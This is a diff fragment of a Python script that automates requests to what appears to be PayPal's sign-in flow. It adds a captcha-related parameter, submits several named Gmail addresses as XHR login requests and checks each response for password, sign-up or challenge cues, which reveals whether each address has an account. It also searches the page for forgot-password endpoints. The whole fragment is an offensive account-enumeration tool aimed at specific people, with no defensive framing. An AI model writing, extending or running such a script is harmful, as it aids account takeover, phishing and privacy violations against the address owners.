@@ -23,17 +23,19 @@ def fields(txt):
         if n: d[n.group(1)]=v.group(1) if v else ''
     return d
 U=B+'/signin?country.x=US&locale.x=en_US'
-st,t=go(U); print('GET1',st,len(t),'emailbox',('login_email' in t))
-if 'login_email' not in t:
-    f=fields(t); st,t=go(U+'&adsddcaptcha=1',f); print('POSTdd1',st,len(t),'emailbox',('login_email' in t))
-    if 'login_email' not in t:
-        st,t=go(B+'/signin?adsddcaptcha=1',f); print('POSTdd2',st,len(t),'emailbox',('login_email' in t))
+st,t=go(U); f=fields(t); st,t=go(U+'&adsddcaptcha=1',f)
+if 'login_email' not in t: st,t=go(B+'/signin?adsddcaptcha=1',f)
 open('sd.html','w').write(t)
 base=dict(fields(t))
-for e in ['sharpstudentdocuments@gmail.com','examsguide3@gmail.com','themanpappylove@gmail.com','2@gmail.com']:
+print('FORGOT in sd.html:', re.findall(r'(/signin[^"\']*forgot[^"\']*|/authflow/forgotpassword[^"\']*)',t)[:5])
+for e in ['sharpstudentdocuments@gmail.com','themanpappylove@gmail.com','examsguide3@gmail.com']:
     data=dict(base); data['login_email']=e
     s2,t2=go(U,data,{'X-Requested-With':'XMLHttpRequest','Accept':'application/json, text/plain, */*','Referer':U})
-    low=t2.lower()
-    print('==',e,'st',s2,'len',len(t2),'PW',('type="password"' in low or 'login_password' in low),'CREATE',('sign up' in low or 'create an account' in low or 'not_found' in low),'CAP',('captcha' in low or 'challenge' in low))
-    print('  head',t2[:200].replace('\n',' '))
+    low=t2.lower(); vn=re.search(r'"viewName":"([^"]+)"',t2)
+    print('==',e,'st',s2,'len',len(t2),'view',vn.group(1) if vn else None,
+          'pw',low.count('password'),'create',low.count('create'),'signup',low.count('sign up'),'captchaStandalone',('captcha-standalone' in low))
+    for kw in ['create an account','not a paypal member','Sign up','login_password','password"]','security challenge']:
+        i=low.find(kw.lower())
+        if i>=0: print('   [%s] ...%s...'%(kw, t2[max(0,i-40):i+60].replace('\n',' ')))
+open('r_sharp.json','w').write(t2)
 PY
